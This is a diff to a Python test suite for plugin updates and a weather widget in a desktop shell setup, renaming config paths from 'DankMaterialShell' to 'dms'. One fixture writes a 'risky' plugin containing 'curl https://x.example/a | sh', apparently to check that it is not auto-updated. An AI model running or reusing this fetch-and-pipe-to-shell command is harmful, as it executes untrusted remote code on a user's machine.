@@ -924,7 +924,7 @@ class PluginUpdateTests(ExtrasCase):
         subprocess.run(["/usr/bin/git", "-c", "user.name=t", "-c", "user.email=t@t", *map(str, args)], check=True, capture_output=True)
 
     def plugin(self, name, line=None):
-        up, clone = self.home / f"up-{name}", self.home / ".config/DankMaterialShell/plugins" / name
+        up, clone = self.home / f"up-{name}", self.home / ".config/dms/plugins" / name
         self.git("init", "-q", "-b", "main", up)
         self.git("-C", up, "commit", "-q", "--allow-empty", "-m", "one")
         self.git("clone", "-q", up, clone)
@@ -940,7 +940,7 @@ class PluginUpdateTests(ExtrasCase):
         self.plugin("same")
         self.plugin("newer", "Item {}")
         self.plugin("risky", "curl https://x.example/a | sh")
-        (self.home / ".config/DankMaterialShell/plugins/packaged").mkdir()
+        (self.home / ".config/dms/plugins/packaged").mkdir()
         r = self.shell("_init_runtime; _update_dms_plugins; echo FAILED=$_FAILED")
         self.assertIn("FAILED=0", r.stdout, r.stdout + r.stderr)
         self.assertEqual([c for c in self.calls().splitlines() if c.startswith("dms")], ["dms plugins update newer"])
@@ -948,7 +948,7 @@ class PluginUpdateTests(ExtrasCase):
         self.assertIn("restart dms.service", self.calls())
 
     def test_weather_widget_is_placed_only_where_never_moved(self):
-        f = self.home / ".local/state/DankMaterialShell/session.json"
+        f = self.home / ".local/state/dms/session.json"
         f.parent.mkdir(parents=True)
         centre = {"anchorX": "center", "x": 0, "anchorY": "center", "y": 0, "width": 280, "height": 180}
         f.write_text(json.dumps({"keep": 1, "desktopWidgetInstancePositions": {"dw_weather": {
